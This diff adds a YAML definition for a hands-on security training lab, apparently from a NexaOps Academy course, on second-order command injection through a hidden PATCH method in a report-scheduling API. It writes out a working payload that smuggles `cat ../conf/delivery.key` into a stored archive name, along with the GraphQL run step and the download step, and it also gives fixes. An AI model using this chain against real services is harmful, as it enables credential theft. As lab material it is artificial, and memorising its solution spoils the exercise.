@@ -1,0 +1,85 @@
+id: rest-report-schedule-patch-chain
+number: 43
+title: "Automation API: a report schedule patched, run and collected"
+category: rest-api
+api: rest
+technique: second-order
+techniques: [options-discovery, undocumented-method, json-merge-patch, stored-value, graphql-mutation, output-redirection, chained-apis]
+difficulty: insane
+summary: >-
+  Report schedules pack the nightly reports into archives that scripts download from the Automation API. The API
+  reference documents reading schedules and downloading archives, nothing more — but the console's own front end
+  changes schedules through a method the reference never listed, and only one media type opens it. A value stored
+  that way waits until the schedule runs, which the ops console GraphQL does on demand, and the run only answers
+  with a status. Find the hidden method, decide what to store, run it from the other API and collect the result
+  from the export folder.
+objective: "Read the report delivery key of `sched-api-01` (rotated on every reset) through the Automation API."
+application:
+  feature: Automation API — report schedules and their archives
+  entry_point: /api/v2
+  route: /api/v2/reports/schedules
+  method: GET
+  vulnerable_parameter: "archiveName (JSON merge patch body of PATCH /api/v2/reports/schedules/{id})"
+  other_parameters: ["Content-Type: application/merge-patch+json", "GraphQL mutation runReportSchedule(id)", "GET /api/v2/reports/exports/{file}", "Authorization: Bearer <API key>"]
+  account: operator
+execution:
+  agent: agent-apisched
+  agent_hostname: sched-api-01
+  environment: "Linux container — Debian 13 (python:3.12-slim), dedicated worker for this lab"
+  operating_system: linux
+  shell: "/bin/sh → dash 0.5.12"
+  invocation: shell
+cwe:
+  primary: CWE-78
+  related: [CWE-77, CWE-20, CWE-912]
+learning_objectives:
+  - "Find an undocumented method with `OPTIONS` (the `Allow` header) when the API reference only lists reads."
+  - "Read a `415 Unsupported Media Type` answer and send a JSON merge patch (RFC 7396, `application/merge-patch+json`)."
+  - "Recognise second-order injection: a value accepted by one request is executed by a later one, through another API."
+  - "Turn a blind command (only a status comes back) into a readable result by redirecting its output into a folder the application serves."
+  - "Chain REST and GraphQL calls into one exploit and script it end to end."
+prerequisites:
+  - "Labs 15 (output redirection through the REST API), 21 (a stored value run later) and 32 (GraphQL mutations)."
+  - "curl or any HTTP client, and your NexaOps API key from Account → API access (or Developers)."
+completion:
+  type: returned-value
+  condition: >-
+    A file downloaded from the report export folder of `sched-api-01` through the Automation API contains the
+    current report delivery key (`rdk-…`, rotated on every reset), while the worker uses its vulnerable
+    implementation.
+reset:
+  procedure:
+    - "Wipe the worker workspace `/srv/agent` and re-seed it: the three schedules with their original archive names, the reports, their archives, the scheduler configuration and a new delivery key."
+    - "Trigger from the Academy (Reset lab environment)."
+  web_datasets: []
+secure_implementation:
+  reference: services/agent/nexaops_agent/labs/api_report_schedules.py::secure_run
+  summary: >-
+    Accepts an archive name only as 1 to 40 lower-case letters, digits or `-` followed by `.tar.gz` — when it is
+    stored and again when a schedule runs — and packs the archive with an argument vector, so no shell ever reads
+    a stored name.
+code:
+  module: api_report_schedules
+  vulnerable: vulnerable_run
+  secure: secure_run
+source_to_sink:
+  - "`OPTIONS /api/v2/reports/schedules/RS-2041` answers `Allow: GET, HEAD, OPTIONS, PATCH`; the OpenAPI document only has GET. A PATCH with `application/json` gets `415` naming `application/merge-patch+json`."
+  - "`PATCH /api/v2/reports/schedules/RS-2041` with `{\"archiveName\": \"a.tar.gz -C ../reports . ; cat ../conf/delivery.key > delivery.txt ; #.tar.gz\"}`: NexaOps forwards the merge patch to `sched-api-01` as `schedules.update`, and `vulnerable_update()` only checks that the name ends in `.tar.gz` before storing it."
+  - "The ops console GraphQL `mutation { runReportSchedule(id: \"RS-2041\") { status } }` sends `schedules.run`; `vulnerable_run()` pastes the stored name into `cd exports && tar -czf {archiveName} -C ../reports .` for /bin/sh: `;` ends the tar command, `cat … > delivery.txt` writes the key into the export folder, `#` comments out the rest."
+  - "`GET /api/v2/reports/exports/delivery.txt` (documented: download a finished archive) returns the key."
+root_cause: >-
+  The rename stores a value that a later run pastes into a shell command line, and the only check — the
+  `.tar.gz` suffix — was written for the archive's file type, not for the shell. A route kept out of the API
+  reference is still reachable, and a value is not safe because it was accepted earlier by a different request.
+remediation:
+  - "Validate stored values with the same allowlist at every entry point and again where they are used: `^[a-z0-9-]{1,40}\\.tar\\.gz$`."
+  - "Never build command lines from stored data: pass the archive path to tar as one argument (`[\"tar\", \"-czf\", f\"exports/{name}\", …]`)."
+  - "Inventory every route a service answers (OPTIONS, method overrides, front-end-only routes) and document or remove it."
+  - "Generate file names on the server; let users choose a label, not a path."
+hints:
+  - "The API reference only reads schedules. Ask the server itself which methods a schedule accepts."
+  - "The hidden method wants a different JSON media type, and it stores what you send — nothing runs until the schedule does. The ops console GraphQL can run it now."
+  - "A run only reports ok or failed, but the archive command runs inside the export folder, and anything written there can be downloaded with `GET /api/v2/reports/exports/{file}`. Keep the `.tar.gz` ending at the very end."
+regression_test: tests/e2e/test_api_lab43.py
+availability:
+  requires: linux-docker
